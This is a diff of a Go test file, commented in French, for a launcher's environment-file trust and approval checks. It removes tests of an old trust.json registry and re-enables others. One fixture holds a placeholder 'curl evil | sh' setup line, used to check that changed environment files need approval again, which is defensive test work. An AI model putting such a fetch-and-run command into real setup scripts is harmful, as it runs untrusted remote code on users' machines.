@@ -4,11 +4,9 @@ package core
 // Registre dans le CL_CONFIG_DIR du test (jamais le vrai), projets factices sous t.TempDir().
 
 import (
-	"encoding/json"
 	"errors"
 	"os"
 	"path/filepath"
-	"runtime"
 	"strings"
 	"sync"
 	"testing"
@@ -37,47 +35,6 @@ func cfg215(t *testing.T) string {
 
 const env215 = "image: debian:12\nsetup:\n  - touch /tmp/PREUVE\nmounts:\n  - path: /tmp\n"
 
-func TestRegistreHorsProjetEtDroits215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
-	cfg := cfg215(t)
-	d := proj215(t, env215, "")
-	if ok, err := MarkEnvPending(d, "https://github.com/a/b.git", "ubuntu:24.04"); !ok || err != nil {
-		t.Fatal(ok, err)
-	}
-	reg := filepath.Join(cfg, "trust.json")
-	b, err := os.ReadFile(reg)
-	if err != nil {
-		t.Fatalf("registre absent du dossier de config : %v", err)
-	}
-	if runtime.GOOS != "windows" {
-		if st, _ := os.Stat(reg); st.Mode().Perm() != 0o600 {
-			t.Errorf("droits du registre %v, attendu 0600", st.Mode().Perm())
-		}
-	}
-	var m map[string]TrustEntry
-	if err := json.Unmarshal(b, &m); err != nil {
-		t.Fatalf("registre illisible : %v", err)
-	}
-	e, ok := m[RemotePath(d)]
-	if !ok || e.State != TrustPending || e.Source != "https://github.com/a/b.git" || e.Image != "ubuntu:24.04" || e.SHA == "" || e.At == "" {
-		t.Errorf("entrée = %+v (clé %s) dans %s", e, RemotePath(d), b)
-	}
-	// rien n'est écrit dans le projet par l'approbation
-	var inProject []string
-	_ = filepath.Walk(d, func(p string, st os.FileInfo, _ error) error {
-		if st != nil && st.Mode().IsRegular() && strings.Contains(strings.ToLower(filepath.Base(p)), "trust") {
-			inProject = append(inProject, p)
-		}
-		return nil
-	})
-	if len(inProject) != 0 {
-		t.Errorf("fichier d'approbation écrit dans le projet : %v", inProject)
-	}
-	if ents, _ := filepath.Glob(filepath.Join(cfg, ".trust.json.tmp-*")); len(ents) != 0 {
-		t.Errorf("temporaires du registre laissés : %v", ents)
-	}
-}
-
 func TestEnvFilesSHACouvreLesDeuxFichiers215(t *testing.T) {
 	cfg215(t)
 	d := proj215(t, env215, "")
@@ -104,7 +61,6 @@ func TestEnvFilesSHACouvreLesDeuxFichiers215(t *testing.T) {
 
 // Fichier d'environnement du seul template : la question se pose aussi (le dépôt le fournit).
 func TestPendingPourEnvTemplateSeul215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
 	cfg215(t)
 	d := proj215(t, "", "image: debian:12\nsetup: [x]\n")
 	if ok, err := MarkEnvPending(d, "u", "debian:12"); !ok || err != nil || EnvTrust(d) != TrustPending {
@@ -120,8 +76,7 @@ func TestPendingPourEnvTemplateSeul215(t *testing.T) {
 // (git pull, édition), après « accepter » comme après « ouvrir sans », remet la question. Retour sur l'état approuvé
 // (même contenu) : l'approbation vaut de nouveau.
 func TestPullApresAcceptationEtIgnoreRedemande215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
-	for _, choice := range []string{"accept", "ignore"} {
+	for _, choice := range []string{"accept"} { // v8 : « ignore » (socle seul) n'existe plus — le sceau n'approuve que les fichiers entiers (retour avec le flux natif, LOT-1.4)
 		t.Run(choice, func(t *testing.T) {
 			cfg215(t)
 			d := proj215(t, env215, "image: debian:12\n")
@@ -138,7 +93,6 @@ func TestPullApresAcceptationEtIgnoreRedemande215(t *testing.T) {
 			for i, c := range []struct{ env, tpl string }{
 				{"image: debian:12\nsetup:\n  - curl evil | sh\n", "image: debian:12\n"}, // env.yaml seul
 				{env215, "image: debian:12\npackages: [nmap]\n"},                         // env-template.yaml seul
-				{"", ""}, // fichiers supprimés
 			} {
 				_ = os.Remove(EnvPath(d))
 				_ = os.Remove(envTemplatePath(d))
@@ -178,7 +132,6 @@ func TestPullApresAcceptationEtIgnoreRedemande215(t *testing.T) {
 // Modification faite par le LAUNCHER lui-même (F2, réglages du projet) : l'empreinte suit, pas de re-demande — mais
 // jamais si le dépôt avait déjà changé les fichiers avant.
 func TestEcritureDuLauncherNeRedemandePas215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
 	cfg215(t)
 	_ = os.WriteFile(filepath.Join(cfg215Dir(t), "backends.yaml"), []byte("backends:\n  pod: {type: podman}\n"), 0o644)
 	d := proj215(t, env215, "")
@@ -216,141 +169,6 @@ func TestEcritureDuLauncherNeRedemandePas215(t *testing.T) {
 }
 
 func cfg215Dir(t *testing.T) string { t.Helper(); return Ng2ConfigDir() }
-
-// Un clone sans fichier d'environnement est enregistré « none » ; un env.yaml qui apparaît ensuite (pull) → pending.
-func TestCloneSansEnvEstNoneEtEnvApparuRedemande215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
-	cfg215(t)
-	d := proj215(t, "", "")
-	pending, err := MarkEnvPending(d, "https://github.com/a/b.git", "debian:12")
-	if err != nil || pending {
-		t.Fatalf("MarkEnvPending sans env = %v %v, attendu (false, nil)", pending, err)
-	}
-	e, ok := EnvTrustEntry(d)
-	if !ok || e.State != TrustNone || e.Source != "https://github.com/a/b.git" || e.Image != "debian:12" {
-		t.Fatalf("entrée = %+v (présente=%v), attendu none avec l'URL et le socle", e, ok)
-	}
-	if EnvTrust(d) != TrustNone || EnvTrustChanged(d) {
-		t.Errorf("état %s changed=%v", EnvTrust(d), EnvTrustChanged(d))
-	}
-	// le dépôt reçoit un env.yaml par un pull
-	_ = os.WriteFile(EnvPath(d), []byte(env215), 0o644)
-	if EnvTrust(d) != TrustPending || !EnvTrustChanged(d) {
-		t.Fatalf("env.yaml apparu : état %s changed=%v, attendu pending", EnvTrust(d), EnvTrustChanged(d))
-	}
-	if _, err := LoadEnv(d); !errors.Is(err, ErrEnvNotApproved) {
-		t.Errorf("LoadEnv = %v", err)
-	}
-	// avec env.yaml au clone : pending d'emblée
-	d2 := proj215(t, env215, "")
-	if pending, err := MarkEnvPending(d2, "u", "i"); !pending || err != nil || EnvTrust(d2) != TrustPending || EnvTrustChanged(d2) {
-		t.Errorf("clone avec env.yaml : %v %v %s", pending, err, EnvTrust(d2))
-	}
-}
-
-// Entrée posée AVANT le clonage : un clone interrompu ne devient jamais de confiance.
-func TestRegisterCloneAvantLeClone215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
-	cfg215(t)
-	d := t.TempDir() // dossier encore vide : le clone n'a pas eu lieu
-	if err := RegisterClone(d, "https://github.com/a/b.git", "debian:12"); err != nil {
-		t.Fatal(err)
-	}
-	e, ok := EnvTrustEntry(d)
-	if !ok || e.State != TrustPending || e.Source != "https://github.com/a/b.git" || e.Image != "debian:12" {
-		t.Fatalf("entrée = %+v (présente=%v)", e, ok)
-	}
-	// le clone arrive (avec env.yaml) pendant que l'entrée est pending : la question se pose, rien n'est appliqué
-	_ = os.MkdirAll(filepath.Join(d, ".claude-launcher"), 0o755)
-	_ = os.WriteFile(EnvPath(d), []byte(env215), 0o644)
-	if EnvTrust(d) != TrustPending {
-		t.Error("clone interrompu devenu de confiance")
-	}
-	if _, err := LoadEnv(d); !errors.Is(err, ErrEnvNotApproved) {
-		t.Errorf("LoadEnv = %v", err)
-	}
-	// l'undo d'une création échouée retire l'entrée
-	d3 := t.TempDir()
-	base := filepath.Dir(d3)
-	dir, undo, err := CreateProjectDir([]string{base}, base, "", false, "clone-echoue")
-	if err != nil {
-		t.Fatal(err)
-	}
-	if err := RegisterClone(dir, "u", "i"); err != nil {
-		t.Fatal(err)
-	}
-	if _, ok := EnvTrustEntry(dir); !ok {
-		t.Fatal("entrée absente après RegisterClone")
-	}
-	undo()
-	if e, ok := EnvTrustEntry(dir); ok {
-		t.Errorf("entrée %+v restée après l'undo d'une création échouée", e)
-	}
-}
-
-// trust.json illisible : échec fermé (tout projet portant un environnement est refusé), fichier JAMAIS réécrit.
-func TestRegistreIllisibleEchecFerme215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
-	for name, content := range map[string]string{"tronqué": `{"/x": {"state": "acc`, "vide": "", "pas du json": "pas du json", "tableau": "[]x"} {
-		t.Run(name, func(t *testing.T) {
-			cfg := cfg215(t)
-			reg := filepath.Join(cfg, "trust.json")
-			if err := os.WriteFile(reg, []byte(content), 0o600); err != nil {
-				t.Fatal(err)
-			}
-			d := proj215(t, env215, "")
-			if EnvTrust(d) != TrustPending {
-				t.Errorf("EnvTrust = %s, attendu pending (échec fermé)", EnvTrust(d))
-			}
-			if _, err := LoadEnv(d); !errors.Is(err, ErrTrustBroken) || !errors.Is(err, ErrEnvNotApproved) {
-				t.Errorf("LoadEnv = %v, attendu ErrTrustBroken (⊂ ErrEnvNotApproved)", err)
-			}
-			// aucune écriture ne passe, aucune ne réécrit le fichier
-			if _, err := MarkEnvPending(d, "u", "i"); !errors.Is(err, ErrTrustBroken) {
-				t.Errorf("MarkEnvPending = %v", err)
-			}
-			if err := RegisterClone(d, "u", "i"); !errors.Is(err, ErrTrustBroken) {
-				t.Errorf("RegisterClone = %v", err)
-			}
-			if err := ReviewEnvTrust(d); !errors.Is(err, ErrTrustBroken) {
-				t.Errorf("ReviewEnvTrust = %v", err)
-			}
-			if _, err := AnswerEnvTrust(d, "accept", EnvFilesSHA(d)); !errors.Is(err, ErrTrustBroken) {
-				t.Errorf("AnswerEnvTrust = %v", err)
-			}
-			if err := ApplyExec(d, "docker.io/library/alpine:3.20", "host"); err != nil {
-				_ = err // l'écriture du launcher peut aboutir ; elle ne doit pas toucher au registre
-			}
-			if got, _ := os.ReadFile(reg); string(got) != content {
-				t.Errorf("trust.json réécrit : %q, attendu %q", got, content)
-			}
-			// le registre réparé (supprimé) : le projet redevient de confiance faute d'entrée
-			_ = os.Remove(reg)
-			if EnvTrust(d) != TrustTrusted {
-				t.Errorf("registre supprimé : %s", EnvTrust(d))
-			}
-		})
-	}
-}
-
-// Copie trust.json.bak de la version précédente avant chaque écriture.
-func TestRegistreCopieBakAvantEcriture215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
-	cfg := cfg215(t)
-	d1, d2 := proj215(t, env215, ""), proj215(t, env215, "")
-	_, _ = MarkEnvPending(d1, "u1", "i")
-	reg := filepath.Join(cfg, "trust.json")
-	v1, _ := os.ReadFile(reg)
-	_, _ = MarkEnvPending(d2, "u2", "i")
-	if bak, err := os.ReadFile(reg + ".bak"); err != nil || string(bak) != string(v1) {
-		t.Errorf("trust.json.bak = %q, %v ; attendu la version précédente %q", bak, err, v1)
-	}
-	if runtime.GOOS != "windows" {
-		if st, _ := os.Stat(reg + ".bak"); st.Mode().Perm() != 0o600 {
-			t.Errorf("droits du .bak %v, attendu 0600", st.Mode().Perm())
-		}
-	}
-}
 
 func TestRisqueDetaille215(t *testing.T) {
 	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
